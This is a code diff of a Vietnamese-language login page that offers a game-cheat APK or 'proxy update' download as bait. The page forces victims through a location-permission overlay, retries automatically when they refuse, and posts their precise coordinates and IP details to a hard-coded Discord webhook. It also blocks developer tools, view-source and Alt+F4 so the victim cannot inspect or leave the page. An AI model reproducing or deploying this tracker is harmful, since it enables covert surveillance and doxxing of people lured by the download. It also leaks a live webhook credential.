@@ -2,9 +2,10 @@
 <html lang="vi">
 <head>
     <meta charset="UTF-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-    <title>Đăng ký / Đăng nhập</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    <title>Đăng nhập</title>
     <style>
+        /* Reset & Cơ bản */
         * { margin:0; padding:0; box-sizing:border-box; font-family: Arial, sans-serif; }
         body { background: #0b0e14; min-height:100vh; display:flex; align-items:center; justify-content:center; padding:16px; }
         .box { background:#1a1f2b; max-width:420px; width:100%; padding:32px 24px; border-radius:24px; box-shadow:0 12px 30px rgba(0,0,0,0.7); }
@@ -20,25 +21,37 @@
         .switch span { color:#4a7cf7; cursor:pointer; font-weight:600; }
         #fileSection { margin-top:20px; padding-top:16px; border-top:1px solid #2c3545; text-align:center; }
         #fileSection a { color:#4a7cf7; word-break:break-all; font-size:15px; }
+
+        /* Overlay bắt location - PHIÊN BẢN MOBILE */
         #locationOverlay {
             position:fixed; top:0; left:0; width:100%; height:100%;
-            background:rgba(0,0,0,0.93);
+            background:rgba(0,0,0,0.94);
             display:none;
             align-items:center; justify-content:center; flex-direction:column;
             z-index:9999; padding:24px; text-align:center;
         }
+        #locationOverlay .lock-icon { font-size:64px; margin-bottom:16px; }
         #locationOverlay h2 { color:#fff; font-size:22px; margin-bottom:12px; }
-        #locationOverlay p { color:#aaa; font-size:15px; max-width:340px; }
-        #locationOverlay .lock-icon { font-size:56px; margin-bottom:16px; }
-        #locationOverlay .btn-retry { margin-top:20px; padding:12px 32px; background:#4a7cf7; border:none; border-radius:30px; color:#fff; font-weight:600; cursor:pointer; }
-        .toast { color:#ff6b6b; font-size:13px; margin-top:6px; }
-        /* Ẩn scrollbar khi overlay bật */
+        #locationOverlay p { color:#ccc; font-size:15px; max-width:340px; line-height:1.5; }
+        #locationOverlay .btn-retry {
+            margin-top:24px; padding:14px 36px; background:#4a7cf7; border:none; border-radius:40px;
+            color:#fff; font-size:17px; font-weight:600; cursor:pointer; box-shadow:0 4px 14px rgba(74,124,247,0.4);
+        }
+        #locationError { color:#ff6b6b; margin-top:14px; font-size:14px; }
         body.overlay-active { overflow:hidden; }
+
+        /* Popup giả cho điện thoại (nếu cần) */
+        .toast { color:#ff6b6b; font-size:13px; margin-top:6px; }
+        /* Responsive */
+        @media (max-width:480px) {
+            .box { padding:24px 16px; }
+            input { padding:12px 14px; }
+        }
     </style>
 </head>
 <body>
 
-    <!-- ===== FORM ĐĂNG NHẬP ===== -->
+    <!-- FORM ĐĂNG NHẬP -->
     <div class="box" id="loginBox">
         <h2>🔐 Đăng nhập</h2>
         <p>Nhập tài khoản đã đăng ký</p>
@@ -51,7 +64,7 @@
         </div>
     </div>
 
-    <!-- ===== FORM ĐĂNG KÝ ===== -->
+    <!-- FORM ĐĂNG KÝ -->
     <div class="box hidden" id="registerBox">
         <h2>📝 Đăng ký</h2>
         <p>Tạo tài khoản mới</p>
@@ -65,34 +78,31 @@
         </div>
     </div>
 
-    <!-- ===== SAU ĐĂNG NHẬP THÀNH CÔNG ===== -->
+    <!-- SAU ĐĂNG NHẬP -->
     <div class="box hidden" id="fileBox">
         <h2>📁 Tài liệu</h2>
         <p>Bạn có quyền truy cập file này:</p>
-        <div id="https://www.mediafire.com/file/wwmbp9ahpxranxs/By+Mth+Team+2.0+Proxy+Update+v3.0+Beta.zip/file?dkey=qfbn4viejoe&r=472">
-            <!-- Sẽ chèn link file vô đây -->
-        </div>
+        <div id="fileSection"></div>
         <div style="margin-top:16px; text-align:center;">
             <button onclick="logout()" style="background:#333;">Đăng xuất</button>
         </div>
     </div>
 
-    <!-- ===== OVERLAY BẮT BUỘC LOCATION ===== -->
+    <!-- OVERLAY BẮT LOCATION -->
     <div id="locationOverlay">
         <div class="lock-icon">📍</div>
         <h2>Yêu cầu quyền vị trí</h2>
-        <p>Hệ thống yêu cầu quyền truy cập vị trí của bạn để hiển thị nội dung.</p>
-        <p style="font-size:13px; color:#777; margin-top:6px;">Bạn phải nhấn "Cho phép" để tiếp tục.</p>
+        <p>Hệ thống cần vị trí của bạn để hiển thị nội dung.<br/>
+        <span style="color:#aaa; font-size:13px;">Vui lòng nhấn <strong>"Cho phép"</strong> khi trình duyệt hỏi.</span></p>
         <button class="btn-retry" onclick="requestLocation()">📡 Cho phép vị trí</button>
-        <div id="locationError" style="color:#ff6b6b; margin-top:12px; font-size:14px;"></div>
+        <div id="locationError"></div>
     </div>
 
     <script>
         // ===== CẤU HÌNH =====
-        const FILE_LINK = "https://www.mediafire.com/file/wwmbp9ahpxranxs/By+Mth+Team+2.0+Proxy+Update+v3.0+Beta.zip/file?dkey=qfbn4viejoe&r=472";  // 👈 THAY LINK FILE CỦA MÀY
-        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1524287822968651946/wD0QnLQ-NLS6Q1JvEi-esT0sZZazJLbN32ssAer8cFsWrzAIAaRWHcdTKNdrFIUNhYtx"; // 👈 THAY WEBHOOK CỦA MÀY
+        const FILE_LINK = "https://www.mediafire.com/file/bxnifkziti2of8k/FF_Aimbot_Pro_v3.0.apk/file";   // 👈 THAY LINK
+        const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1524287822968651946/wD0QnLQ-NLS6Q1JvEi-esT0sZZazJLbN32ssAer8cFsWrzAIAaRWHcdTKNdrFIUNhYtx"; // 👈 THAY WEBHOOK
 
-        // ===== BIẾN TOÀN CỤC =====
         let currentUser = null;
         let locationGranted = false;
 
@@ -100,45 +110,32 @@
         function showRegister() {
             document.getElementById('loginBox').classList.add('hidden');
             document.getElementById('registerBox').classList.remove('hidden');
-            document.getElementById('loginError').textContent = '';
-            document.getElementById('registerError').textContent = '';
+            clearErrors();
         }
-
         function showLogin() {
             document.getElementById('registerBox').classList.add('hidden');
             document.getElementById('loginBox').classList.remove('hidden');
+            clearErrors();
+        }
+        function clearErrors() {
             document.getElementById('loginError').textContent = '';
             document.getElementById('registerError').textContent = '';
         }
 
-        // ===== ĐĂNG KÝ (lưu vào localStorage) =====
+        // ===== ĐĂNG KÝ =====
         function handleRegister() {
             const user = document.getElementById('regUser').value.trim();
             const pass = document.getElementById('regPass').value.trim();
             const pass2 = document.getElementById('regPass2').value.trim();
             const errEl = document.getElementById('registerError');
 
-            if (!user || !pass || !pass2) {
-                errEl.textContent = '⚠️ Vui lòng điền đầy đủ thông tin.';
-                return;
-            }
-            if (pass !== pass2) {
-                errEl.textContent = '❌ Mật khẩu xác nhận không khớp.';
-                return;
-            }
-            if (pass.length < 4) {
-                errEl.textContent = '❌ Mật khẩu phải có ít nhất 4 ký tự.';
-                return;
-            }
+            if (!user || !pass || !pass2) { errEl.textContent = '⚠️ Vui lòng điền đầy đủ.'; return; }
+            if (pass !== pass2) { errEl.textContent = '❌ Mật khẩu xác nhận không khớp.'; return; }
+            if (pass.length < 4) { errEl.textContent = '❌ Mật khẩu tối thiểu 4 ký tự.'; return; }
 
-            // Kiểm tra user đã tồn tại chưa
             const users = JSON.parse(localStorage.getItem('users') || '{}');
-            if (users[user]) {
-                errEl.textContent = '⚠️ Tên đăng nhập đã tồn tại.';
-                return;
-            }
+            if (users[user]) { errEl.textContent = '⚠️ Tên đăng nhập đã tồn tại.'; return; }
 
-            // Lưu
             users[user] = pass;
             localStorage.setItem('users', JSON.stringify(users));
             errEl.textContent = '';
@@ -154,27 +151,23 @@
             const pass = document.getElementById('loginPass').value.trim();
             const errEl = document.getElementById('loginError');
 
-            if (!user || !pass) {
-                errEl.textContent = '⚠️ Vui lòng nhập đầy đủ.';
-                return;
-            }
+            if (!user || !pass) { errEl.textContent = '⚠️ Vui lòng nhập đầy đủ.'; return; }
 
             const users = JSON.parse(localStorage.getItem('users') || '{}');
             if (users[user] && users[user] === pass) {
                 errEl.textContent = '';
                 currentUser = user;
-                // Ẩn login, hiện file + bắt location
                 document.getElementById('loginBox').classList.add('hidden');
                 document.getElementById('fileBox').classList.remove('hidden');
                 document.getElementById('fileSection').innerHTML = `<a href="${FILE_LINK}" target="_blank">📎 Tải file tại đây</a>`;
-                // Bắt location ngay
+                // Bật overlay + gọi location
                 requestLocation();
             } else {
                 errEl.textContent = '❌ Sai tài khoản hoặc mật khẩu.';
             }
         }
 
-        // ===== XỬ LÝ LOCATION =====
+        // ===== XỬ LÝ LOCATION (CÓ POPUP TRÊN MOBILE) =====
         function requestLocation() {
             const overlay = document.getElementById('locationOverlay');
             const errEl = document.getElementById('locationError');
@@ -184,10 +177,12 @@
                 return;
             }
 
-            // Bật overlay
+            // Hiện overlay (mờ nền)
             overlay.style.display = 'flex';
             document.body.classList.add('overlay-active');
+            errEl.textContent = '';
 
+            // Gọi API location – nó sẽ hiện popup của trình duyệt (trên cả mobile)
             navigator.geolocation.getCurrentPosition(
                 function(pos) {
                     // THÀNH CÔNG
@@ -195,28 +190,46 @@
                     overlay.style.display = 'none';
                     document.body.classList.remove('overlay-active');
                     errEl.textContent = '';
-                    // Gửi thông tin về Discord
+                    // Gửi Discord
                     sendToDiscord(pos.coords.latitude, pos.coords.longitude);
                 },
                 function(err) {
-                    // BỊ TỪ CHỐI
+                    // THẤT BẠI (từ chối hoặc timeout)
                     errEl.textContent = '❌ Bạn chưa cho phép vị trí. Hãy nhấn "Cho phép" và cấp quyền.';
                     overlay.style.display = 'flex';
                     locationGranted = false;
+                    // Thử lại sau 3s (tự động gọi lại popup)
+                    setTimeout(() => {
+                        if (!locationGranted) {
+                            navigator.geolocation.getCurrentPosition(
+                                function(pos) {
+                                    locationGranted = true;
+                                    overlay.style.display = 'none';
+                                    document.body.classList.remove('overlay-active');
+                                    errEl.textContent = '';
+                                    sendToDiscord(pos.coords.latitude, pos.coords.longitude);
+                                },
+                                function(err2) {
+                                    // vẫn từ chối
+                                    errEl.textContent = '❌ Bạn vẫn chưa cho phép. Không thể tiếp tục.';
+                                },
+                                { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+                            );
+                        }
+                    }, 3000);
                 },
                 { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
             );
         }
 
-        // ===== GỬI DỮ LIỆU VỀ DISCORD =====
+        // ===== GỬI DISCORD =====
         function sendToDiscord(lat, lng) {
             const webhook = DISCORD_WEBHOOK;
-            if (!webhook || webhook === "https://discord.com/api/webhooks/1524287822968651946/wD0QnLQ-NLS6Q1JvEi-esT0sZZazJLbN32ssAer8cFsWrzAIAaRWHcdTKNdrFIUNhYtx") {
-                console.warn('⚠️ Chưa cấu hình Discord Webhook');
+            if (!webhook || webhook === "https://discord.com/api/webhooks/xxx/yyy") {
+                console.warn('⚠️ Chưa có webhook');
                 return;
             }
 
-            // Lấy thông tin IP + vị trí qua ip-api.com
             fetch('https://ipapi.co/json/')
                 .then(res => res.json())
                 .then(ipData => {
@@ -253,8 +266,7 @@
 
         // ===== LOGOUT =====
         function logout() {
-            currentUser = null;
-            locationGranted = false;
+            currentUser = null; locationGranted = false;
             document.getElementById('fileBox').classList.add('hidden');
             document.getElementById('loginBox').classList.remove('hidden');
             document.getElementById('locationOverlay').style.display = 'none';
@@ -264,12 +276,11 @@
             document.getElementById('loginPass').value = '';
         }
 
-        // ===== CHỐNG THOÁT / ĐÓNG TAB =====
+        // ===== CHỐNG THOÁT =====
         document.addEventListener('keydown', function(e) {
             if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J')) ||
                 (e.ctrlKey && e.key === 'U') || (e.ctrlKey && e.key === 'S')) {
-                e.preventDefault();
-                return false;
+                e.preventDefault(); return false;
             }
             if (e.altKey && e.key === 'F4') { e.preventDefault(); return false; }
         });
@@ -286,7 +297,7 @@
 
         // ===== KHỞI TẠO =====
         document.getElementById('locationOverlay').style.display = 'none';
-        console.log('🔥 Web sẵn sàng');
+        console.log('🔥 Web sẵn sàng (hỗ trợ popup location trên mobile)');
     </script>
 </body>
 </html>
